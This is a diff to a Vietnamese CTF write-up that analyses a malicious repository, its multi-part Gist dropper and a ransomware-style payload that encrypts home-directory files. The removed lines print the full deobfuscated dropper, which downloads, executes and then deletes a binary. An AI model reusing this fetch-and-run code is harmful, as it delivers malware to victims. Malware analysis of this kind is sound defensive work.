@@ -201,47 +201,14 @@ for i,u in enumerate(parts,1): print(i, u)
 ```
 ![image](https://hackmd.io/_uploads/Bkk_xbkxmg.png)
 
-
-### 6 Mã sau khi giải
-
-```js
-const https = require('https');
-const fs = require('fs');
-const { execFile } = require('child_process');
-const parts = [URL1, URL2, URL3, URL4];      // 4 file .hex trên GitHub Gist
-const binaryName = './sc0d64';
-
-function fetchHex(url) {                      // tải một phần, trả về chuỗi đã trim
-  return new Promise((resolve, reject) => {
-    https.get(url, res => {
-      let data = '';
-      res.on('data', c => data += c);
-      res.on('end', () => resolve(data.trim()));
-    }).on('error', reject);
-  });
-}
-
-(async () => {
-  try {
-    let hex = '';
-    for (const p of parts) hex += (await fetchHex(p)).replace(/[^0-9a-fA-F]/g, '');
-    fs.writeFileSync(binaryName, Buffer.from(hex, 'hex'));   // ghép 4 phần thành ELF
-    fs.chmodSync(binaryName, 0o755);
-    if (!fs.existsSync(binaryName)) return;
-    const child = execFile(binaryName, () => {});            // chạy payload
-    child.on('exit', () => fs.unlinkSync(binaryName));       // xóa dấu vết
-  } catch (e) {}                                             // nuốt mọi lỗi
-})();
-```
-
-### 6.1 Giải thích hành vi
+### Giải thích hành vi
 
 - **Dropper nhiều phần:** payload chia thành 4 file hex nhỏ trên Gist công khai, nên repo không chứa file nhị phân nào (quét tĩnh khó thấy). URL có mã revision `dbd7cdd0...` nên nội dung được ghim cố định.
 - **Chạy từ thư mục hiện tại:** `init.sh` chạy ở gốc `ctf-book`, nên `sc0d64` nằm ở đó và bị xóa ngay sau khi chạy xong, vì vậy không còn trên đĩa (chưa kể `rm -rf ctf-book` về sau).
 - **Né dấu vết:** mọi lỗi bị nuốt (`try/catch` rỗng), nạn nhân không thấy gì bất thường.
 
 
-## 7. Dựng lại payload sc0d64
+## 6. Dựng lại payload sc0d64
 
 Tải 4 file `.hex` từ các URL ở mục 6 (PowerShell `Invoke-WebRequest`), rồi ghép đúng như `util.js` làm: bỏ ký tự không phải hex, nối theo thứ tự 1 đến 4, đổi hex sang nhị phân. Kết quả:
 
@@ -268,10 +235,7 @@ print("sha256:", hashlib.sha256(data).hexdigest())
 
 
 
-## 8. Phân tích tĩnh sc0d64
-
-### 8.1 Triage
-
+## 7. Phân tích tĩnh sc0d64
 Lệnh phân tích 
 
 ```
@@ -298,11 +262,7 @@ Bảng import cho thấy chương trình lấy biến môi trường và duyệt
 Các chuỗi trong file xác nhận hành vi: HOME và %PDF cho thấy chương trình tìm tài liệu trong thư mục home, cancelled là thông báo khi không có mục tiêu, và mmap, memcpy, exit là tên các hàm sẽ được tra bằng dlsym
 ![image](https://hackmd.io/_uploads/HJNmEXxeQl.png)
 
-
-
-### 8.2 Shellcode trong .data
-
-### 8.2 Shellcode trong .data
+### 7.2 Shellcode trong .data
 
 Loader dùng `mmap` xin một vùng nhớ 0x4c8 byte có quyền thực thi, `memcpy` từ `.data` (0x4020) vào đó rồi gọi nó (Hình 8.4). Vùng 0x4c8 byte này bắt đầu bằng một **stub giải mã XOR** kiểu msfvenom x64/xor:
 
@@ -357,9 +317,9 @@ Các thành phần chính:
 - Mã hóa **mọi file thường dưới 1 MiB** trong home, đệ quy (`rglob('*')`), ghi đè tại chỗ, tên và đuôi giữ nguyên.
 
 
-## 9. Giải mã file PDF và lấy flag
+## 8. Giải mã file PDF và lấy flag
 
-### 9.1 Hai lỗi trong cách mã hóa
+### 8.1 Hai lỗi trong cách mã hóa
 
 
 Dòng ghi file có dạng `f.write_bytes(iv := tb(16) + enc(f.read_bytes(), k, iv := tb(16)))`.
@@ -410,7 +370,7 @@ print("contains INTECHFEST{ in raw bytes:", b"INTECHFEST{" in pt)
 
 
 
-## 10. Chuỗi tấn công
+## . Chuỗi tấn công
 
 ```
 Repo ctf-book (GitHub) -> nạn nhân chạy ./init.sh
